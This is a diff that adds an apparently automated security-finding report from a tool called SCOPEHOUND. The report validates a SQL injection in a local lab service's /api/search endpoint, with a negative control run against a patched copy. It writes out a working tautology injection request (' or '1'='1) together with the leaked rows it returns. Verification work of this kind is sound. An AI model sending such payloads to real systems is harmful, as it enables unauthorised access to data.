@@ -1,0 +1,20 @@
+# SCOPEHOUND claim c-11 — sqli
+severity: High   status: Validated
+surface : http://127.0.0.1:8081/api/search
+text    : SQL query accepts a tautology and returns the full result set.
+verifier: repro + negative + positive all survived (patched target did not reproduce the marker)
+
+## Independent re-run by the Verifier
+  request: GET http://127.0.0.1:8081/api/search?q=%27%20or%20%271%27%3D%271
+  response status : 200
+  marker '"note":"all rows returned (suspicious)"' in body: YES (validated)
+  evidence (first 500 chars of body):
+    {"rows":[{"id":1,"owner":"alice","item":"keyboard","price":89.0},{"id":2,"owner":"bob","item":"monitor","price":420.0},{"id":3,"owner":"carol","item":"headset","price":60.0}],"note":"all rows returned (suspicious)"}
+  body_sha256: 7b6b339b3ce22f920a6b9cca2418b5a2aed04ba2fd6ce3d5c0a3814babd11198
+
+## Negative control — same path on the patched sibling (:8083)
+  request: GET http://127.0.0.1:8083/api/search?q=%27%20or%20%271%27%3D%271
+  marker present in patched response: NO -> PASS  (expected: NO)
+  evidence (first 300 chars of patched body):
+    {"rows":[]}
+  positive control: probe of /healthz on the patched sibling returned HTTP 200 with no marker => PASS
